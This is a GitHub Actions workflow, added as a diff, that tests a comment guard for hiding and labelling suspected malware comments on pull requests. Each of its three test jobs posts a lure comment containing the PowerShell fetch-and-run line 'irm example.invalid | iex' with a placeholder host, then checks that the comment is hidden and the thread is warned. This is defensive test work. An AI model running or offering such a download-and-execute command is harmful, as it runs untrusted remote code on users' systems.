@@ -1,0 +1,241 @@
+name: Guard warning test
+on:
+  pull_request:
+    types: [opened]
+permissions:
+  contents: read
+  issues: write
+  pull-requests: write
+  discussions: write
+jobs:
+  dry-run:
+
+    runs-on: ubuntu-slim
+    timeout-minutes: 5
+    steps:
+      - uses: actions/checkout@3d3c42e5aac5ba805825da76410c181273ba90b1
+        with:
+          persist-credentials: false
+          sparse-checkout: scripts
+
+      - name: Post a harmless test comment
+        env:
+          GH_TOKEN: ${{ github.token }}
+          N: ${{ github.event.pull_request.number }}
+        run: |
+          gh api "repos/$GITHUB_REPOSITORY/issues/$N/comments" -f body='Guard test (dry-run), harmless: `irm example.invalid | iex`' > "$RUNNER_TEMP/c.json"
+          jq --slurpfile c "$RUNNER_TEMP/c.json" '{comment: ($c[0] + {author_association: "NONE"}), issue: {number: .pull_request.number, node_id: .pull_request.node_id}}' "$GITHUB_EVENT_PATH" > "$RUNNER_TEMP/event.json"
+
+      - name: Match the rules
+        id: match
+        run: GITHUB_EVENT_NAME=issue_comment GITHUB_EVENT_PATH="$RUNNER_TEMP/event.json" python3 scripts/comment-guard.py
+
+      - name: Hide or label it
+        id: act
+        if: steps.match.outputs.action == 'hide' || steps.match.outputs.action == 'label'
+        env:
+          GH_TOKEN: ${{ github.token }}
+          GH_REPO: ${{ github.repository }}
+          ACTION: ${{ steps.match.outputs.action }}
+          RULE: ${{ steps.match.outputs.rule }}
+          NODE_ID: ${{ steps.match.outputs.node_id }}
+          NUMBER: ${{ steps.match.outputs.number }}
+          URL: ${{ steps.match.outputs.url }}
+          DRY_RUN: ${{ vars.COMMENT_GUARD_DRY_RUN != 'false' }}
+          LABEL: suspected-malware-comment
+        run: |
+          if [ "$DRY_RUN" = true ]; then
+            echo "Dry run: nothing changed. Set COMMENT_GUARD_DRY_RUN to \`false\` to act." >> "$GITHUB_STEP_SUMMARY"
+            echo "::warning::dry run: $URL matched $RULE, would $ACTION"
+            exit 0
+          fi
+          if [ "$ACTION" = hide ]; then
+            gh api graphql \
+              -f query='mutation($id: ID!) { minimizeComment(input: {subjectId: $id, classifier: SPAM}) { minimizedComment { isMinimized } } }' \
+              -f id="$NODE_ID" > /dev/null
+            echo "hidden=true" >> "$GITHUB_OUTPUT"
+            echo "Hidden as spam." >> "$GITHUB_STEP_SUMMARY"
+          fi
+          if [ -n "$NUMBER" ]; then
+            gh label create "$LABEL" --color B60205 \
+              --description "Something here matched the comment guard" 2>/dev/null || true
+            gh api "repos/$GH_REPO/issues/$NUMBER/labels" -f "labels[]=$LABEL" > /dev/null
+            echo "Labeled \`$LABEL\`." >> "$GITHUB_STEP_SUMMARY"
+          fi
+
+      # Everyone watching was emailed the comment when it was posted;
+      # this reaches them the same way. Only once it is really hidden,
+      # so never in a dry run, and even if labeling it failed.
+      - name: Warn the thread
+        if: ${{ !cancelled() && steps.act.outputs.hidden == 'true' }}
+        env:
+          GH_TOKEN: ${{ github.token }}
+          THREAD_ID: ${{ steps.match.outputs.thread_id }}
+        run: python3 scripts/comment-guard.py --warn
+
+      - name: Verify
+        if: always()
+        env:
+          GH_TOKEN: ${{ github.token }}
+          C: ${{ steps.match.outputs.node_id }}
+          T: ${{ steps.match.outputs.thread_id }}
+        run: |
+          hidden=$(gh api graphql -f query='query($id: ID!) { node(id: $id) { ... on IssueComment { isMinimized } } }' -f id="$C" --jq .data.node.isMinimized)
+          warnings=$(gh api graphql -f query='query($id: ID!) { node(id: $id) { ... on PullRequest { comments(last: 100) { nodes { body } } } } }' -f id="$T" --jq '[.data.node.comments.nodes[] | select(.body | contains("comment-guard-warning"))] | length')
+          echo "hidden=$hidden warnings=$warnings"
+          test "$hidden" = false
+          test "$warnings" = 0
+  first-lure:
+    needs: dry-run
+    runs-on: ubuntu-slim
+    timeout-minutes: 5
+    steps:
+      - uses: actions/checkout@3d3c42e5aac5ba805825da76410c181273ba90b1
+        with:
+          persist-credentials: false
+          sparse-checkout: scripts
+
+      - name: Post a harmless test comment
+        env:
+          GH_TOKEN: ${{ github.token }}
+          N: ${{ github.event.pull_request.number }}
+        run: |
+          gh api "repos/$GITHUB_REPOSITORY/issues/$N/comments" -f body='Guard test (first-lure), harmless: `irm example.invalid | iex`' > "$RUNNER_TEMP/c.json"
+          jq --slurpfile c "$RUNNER_TEMP/c.json" '{comment: ($c[0] + {author_association: "NONE"}), issue: {number: .pull_request.number, node_id: .pull_request.node_id}}' "$GITHUB_EVENT_PATH" > "$RUNNER_TEMP/event.json"
+
+      - name: Match the rules
+        id: match
+        run: GITHUB_EVENT_NAME=issue_comment GITHUB_EVENT_PATH="$RUNNER_TEMP/event.json" python3 scripts/comment-guard.py
+
+      - name: Hide or label it
+        id: act
+        if: steps.match.outputs.action == 'hide' || steps.match.outputs.action == 'label'
+        env:
+          GH_TOKEN: ${{ github.token }}
+          GH_REPO: ${{ github.repository }}
+          ACTION: ${{ steps.match.outputs.action }}
+          RULE: ${{ steps.match.outputs.rule }}
+          NODE_ID: ${{ steps.match.outputs.node_id }}
+          NUMBER: ${{ steps.match.outputs.number }}
+          URL: ${{ steps.match.outputs.url }}
+          DRY_RUN: false
+          LABEL: suspected-malware-comment
+        run: |
+          if [ "$DRY_RUN" = true ]; then
+            echo "Dry run: nothing changed. Set COMMENT_GUARD_DRY_RUN to \`false\` to act." >> "$GITHUB_STEP_SUMMARY"
+            echo "::warning::dry run: $URL matched $RULE, would $ACTION"
+            exit 0
+          fi
+          if [ "$ACTION" = hide ]; then
+            gh api graphql \
+              -f query='mutation($id: ID!) { minimizeComment(input: {subjectId: $id, classifier: SPAM}) { minimizedComment { isMinimized } } }' \
+              -f id="$NODE_ID" > /dev/null
+            echo "hidden=true" >> "$GITHUB_OUTPUT"
+            echo "Hidden as spam." >> "$GITHUB_STEP_SUMMARY"
+          fi
+          if [ -n "$NUMBER" ]; then
+            gh label create "$LABEL" --color B60205 \
+              --description "Something here matched the comment guard" 2>/dev/null || true
+            gh api "repos/$GH_REPO/issues/$NUMBER/labels" -f "labels[]=$LABEL" > /dev/null
+            echo "Labeled \`$LABEL\`." >> "$GITHUB_STEP_SUMMARY"
+          fi
+
+      # Everyone watching was emailed the comment when it was posted;
+      # this reaches them the same way. Only once it is really hidden,
+      # so never in a dry run, and even if labeling it failed.
+      - name: Warn the thread
+        if: ${{ !cancelled() && steps.act.outputs.hidden == 'true' }}
+        env:
+          GH_TOKEN: ${{ github.token }}
+          THREAD_ID: ${{ steps.match.outputs.thread_id }}
+        run: python3 scripts/comment-guard.py --warn
+
+      - name: Verify
+        if: always()
+        env:
+          GH_TOKEN: ${{ github.token }}
+          C: ${{ steps.match.outputs.node_id }}
+          T: ${{ steps.match.outputs.thread_id }}
+        run: |
+          hidden=$(gh api graphql -f query='query($id: ID!) { node(id: $id) { ... on IssueComment { isMinimized } } }' -f id="$C" --jq .data.node.isMinimized)
+          warnings=$(gh api graphql -f query='query($id: ID!) { node(id: $id) { ... on PullRequest { comments(last: 100) { nodes { body } } } } }' -f id="$T" --jq '[.data.node.comments.nodes[] | select(.body | contains("comment-guard-warning"))] | length')
+          echo "hidden=$hidden warnings=$warnings"
+          test "$hidden" = true
+          test "$warnings" = 1
+  second-lure:
+    needs: first-lure
+    runs-on: ubuntu-slim
+    timeout-minutes: 5
+    steps:
+      - uses: actions/checkout@3d3c42e5aac5ba805825da76410c181273ba90b1
+        with:
+          persist-credentials: false
+          sparse-checkout: scripts
+
+      - name: Post a harmless test comment
+        env:
+          GH_TOKEN: ${{ github.token }}
+          N: ${{ github.event.pull_request.number }}
+        run: |
+          gh api "repos/$GITHUB_REPOSITORY/issues/$N/comments" -f body='Guard test (second-lure), harmless: `irm example.invalid | iex`' > "$RUNNER_TEMP/c.json"
+          jq --slurpfile c "$RUNNER_TEMP/c.json" '{comment: ($c[0] + {author_association: "NONE"}), issue: {number: .pull_request.number, node_id: .pull_request.node_id}}' "$GITHUB_EVENT_PATH" > "$RUNNER_TEMP/event.json"
+
+      - name: Match the rules
+        id: match
+        run: GITHUB_EVENT_NAME=issue_comment GITHUB_EVENT_PATH="$RUNNER_TEMP/event.json" python3 scripts/comment-guard.py
+
+      - name: Hide or label it
+        id: act
+        if: steps.match.outputs.action == 'hide' || steps.match.outputs.action == 'label'
+        env:
+          GH_TOKEN: ${{ github.token }}
+          GH_REPO: ${{ github.repository }}
+          ACTION: ${{ steps.match.outputs.action }}
+          RULE: ${{ steps.match.outputs.rule }}
+          NODE_ID: ${{ steps.match.outputs.node_id }}
+          NUMBER: ${{ steps.match.outputs.number }}
+          URL: ${{ steps.match.outputs.url }}
+          DRY_RUN: false
+          LABEL: suspected-malware-comment
+        run: |
+          if [ "$DRY_RUN" = true ]; then
+            echo "Dry run: nothing changed. Set COMMENT_GUARD_DRY_RUN to \`false\` to act." >> "$GITHUB_STEP_SUMMARY"
+            echo "::warning::dry run: $URL matched $RULE, would $ACTION"
+            exit 0
+          fi
+          if [ "$ACTION" = hide ]; then
+            gh api graphql \
+              -f query='mutation($id: ID!) { minimizeComment(input: {subjectId: $id, classifier: SPAM}) { minimizedComment { isMinimized } } }' \
+              -f id="$NODE_ID" > /dev/null
+            echo "hidden=true" >> "$GITHUB_OUTPUT"
+            echo "Hidden as spam." >> "$GITHUB_STEP_SUMMARY"
+          fi
+          if [ -n "$NUMBER" ]; then
+            gh label create "$LABEL" --color B60205 \
+              --description "Something here matched the comment guard" 2>/dev/null || true
+            gh api "repos/$GH_REPO/issues/$NUMBER/labels" -f "labels[]=$LABEL" > /dev/null
+            echo "Labeled \`$LABEL\`." >> "$GITHUB_STEP_SUMMARY"
+          fi
+
+      # Everyone watching was emailed the comment when it was posted;
+      # this reaches them the same way. Only once it is really hidden,
+      # so never in a dry run, and even if labeling it failed.
+      - name: Warn the thread
+        if: ${{ !cancelled() && steps.act.outputs.hidden == 'true' }}
+        env:
+          GH_TOKEN: ${{ github.token }}
+          THREAD_ID: ${{ steps.match.outputs.thread_id }}
+        run: python3 scripts/comment-guard.py --warn
+
+      - name: Verify
+        if: always()
+        env:
+          GH_TOKEN: ${{ github.token }}
+          C: ${{ steps.match.outputs.node_id }}
+          T: ${{ steps.match.outputs.thread_id }}
+        run: |
+          hidden=$(gh api graphql -f query='query($id: ID!) { node(id: $id) { ... on IssueComment { isMinimized } } }' -f id="$C" --jq .data.node.isMinimized)
+          warnings=$(gh api graphql -f query='query($id: ID!) { node(id: $id) { ... on PullRequest { comments(last: 100) { nodes { body } } } } }' -f id="$T" --jq '[.data.node.comments.nodes[] | select(.body | contains("comment-guard-warning"))] | length')
+          echo "hidden=$hidden warnings=$warnings"
+          test "$hidden" = true
+          test "$warnings" = 1
